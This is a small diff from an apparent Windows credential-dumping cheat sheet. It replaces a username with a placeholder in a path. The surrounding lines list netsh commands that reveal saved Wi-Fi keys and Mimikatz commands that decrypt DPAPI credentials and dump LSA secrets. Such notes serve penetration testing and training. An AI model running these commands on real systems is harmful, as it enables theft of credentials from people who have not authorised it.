@@ -204,7 +204,7 @@ netsh wlan show profiles
 netsh wlan show profile name="SSID" key=clear
 
 # DPAPI — Mimikatz
-mimikatz# dpapi::cred /in:C:\Users\user\AppData\Local\Microsoft\Credentials\*
+mimikatz# dpapi::cred /in:C:\Users\<USER>\AppData\Local\Microsoft\Credentials\*
 
 # LSA secrets (admin)
 mimikatz# lsadump::secrets
